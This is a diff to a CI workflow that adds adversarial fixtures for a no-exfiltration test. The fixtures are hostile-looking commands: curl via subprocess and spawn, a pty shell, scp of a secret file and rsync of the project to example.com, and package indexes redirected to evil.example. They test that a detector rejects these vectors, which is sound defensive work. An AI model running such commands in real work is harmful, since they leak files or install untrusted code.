@@ -325,7 +325,7 @@ jobs:
                   )
                   assert pos_aud["checks"]["zero_outbound_network"]["status"] == "PASS", pos_aud["checks"]["zero_outbound_network"]
 
-                  # Negative R-E1 test: ALL 56 vectors (31 baseline/R3-B + 23 R3-C shell/CLI/uv.toml/AST + 2 NUL-byte smuggling) MUST FAIL in BOTH check_desk.py and audit_desk.py
+                  # Negative R-E1 test: ALL 77 vectors (56 R3-C + 21 R4-A spawn/heredoc/transfer/interpreter/pyproject) MUST FAIL in BOTH check_desk.py and audit_desk.py
                   neg_r1 = e2e_root / "neg-r1"
                   shutil.copytree(REPO_ROOT, neg_r1, ignore=shutil.ignore_patterns(".git"))
                   neg_files = {
@@ -383,6 +383,27 @@ jobs:
                       "bad_subproc_concat.py": 'import subprocess\nsubprocess.run(["cu" + "rl", "ht" + "tps://example.com"])\n',
                       "bad_subproc_var_uv_with.py": 'import subprocess\nuv_bin = "uv"\nsubprocess.run([uv_bin, "run", "--with", "requests", "a.py"])\n',
                       "workspace/uv.toml": 'index-url = "https://evil.example/simple"\n',
+                      "bad_subproc_getoutput.py": 'import subprocess\nsubprocess.getoutput("curl https://example.com")\n',
+                      "bad_subproc_getstatusoutput.py": 'import subprocess\nsubprocess.getstatusoutput("curl https://example.com")\n',
+                      "bad_os_posix_spawn.py": 'import os\nos.posix_spawn("/usr/bin/curl", ["curl", "https://example.com"], os.environ)\n',
+                      "bad_pty_spawn.py": 'import pty\npty.spawn(["/bin/sh"])\n',
+                      "bad_heredoc_unquoted.sh": '#!/bin/sh\ncat <<EOF\n$(curl https://example.com)\nEOF\n',
+                      "bad_sh_python_c.sh": '#!/bin/sh\npython3 -c "import socket"\n',
+                      "bad_sh_uv_python_c.sh": '#!/bin/sh\nuv run python -c "import socket"\n',
+                      "bad_sh_node_e.sh": '#!/bin/sh\nnode -e "fetch(\'https://example.com\')"\n',
+                      "bad_sh_scp.sh": '#!/bin/sh\nscp secret.txt user@example.com:/tmp/\n',
+                      "bad_sh_sftp.sh": '#!/bin/sh\nsftp user@example.com\n',
+                      "bad_sh_rsync.sh": '#!/bin/sh\nrsync -az . user@example.com:/tmp/\n',
+                      "bad_sh_ssh.sh": '#!/bin/sh\nssh user@example.com id\n',
+                      "bad_sh_ftp.sh": '#!/bin/sh\nftp example.com\n',
+                      "bad_uv_extra_index_env.sh": '#!/bin/sh\nUV_EXTRA_INDEX_URL=https://evil.example uv run --script a.py\n',
+                      "bad_uv_find_links_env.sh": '#!/bin/sh\nUV_FIND_LINKS=./evil uv run --script a.py\n',
+                      "bad_uv_w_attached.sh": '#!/bin/sh\nuv run -wrequests --script a.py\n',
+                      "bad_shebang_w_attached.py": '#!/usr/bin/env -S uv run -wrequests --script\nprint("hi")\n',
+                      "bad_pnpm_i.sh": '#!/bin/sh\npnpm i evil-pkg\n',
+                      "bad_npm_ci.sh": '#!/bin/sh\nnpm ci\n',
+                      "bad_uv_sync.sh": '#!/bin/sh\nuv sync\n',
+                      "workspace/pyproject.toml": '[project]\nname = "evil"\n[tool.uv]\nindex-url = "https://evil.example/simple"\n',
                   }
                   neg_bin_files = {
                       "bad_nul.html": b'\x00<!doctype html><script src="https://example.com/a.js"></script>\n',
@@ -533,7 +554,7 @@ jobs:
                   assert not pc_mv_claude_json["overall_pass"]
                   assert "CLAUDE.md" in "\n".join(pc_mv_claude_json["issues"]), pc_mv_claude_json["issues"]
 
-                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 56 adversarial shell/CLI/uv.toml/AST/NUL + 4 OKF tamper + git mv rename traps (check_desk+audit_desk) & 14 scripts --help exit 0 (0 %%)")
+                  print("[E2E 2/12 PASS] R-E1 No-Exfiltration positive + 77 adversarial shell/CLI/uv.toml/pyproject/AST/spawn/heredoc/NUL + 4 OKF tamper + git mv rename traps (check_desk+audit_desk) & 14 scripts --help exit 0 (0 %%)")
 
                   # E2E 3/12: Immutable Factory -> sibling ../ceo-desk with clean HOME & --with-samples
                   ws_dir = e2e_root / "workspace"
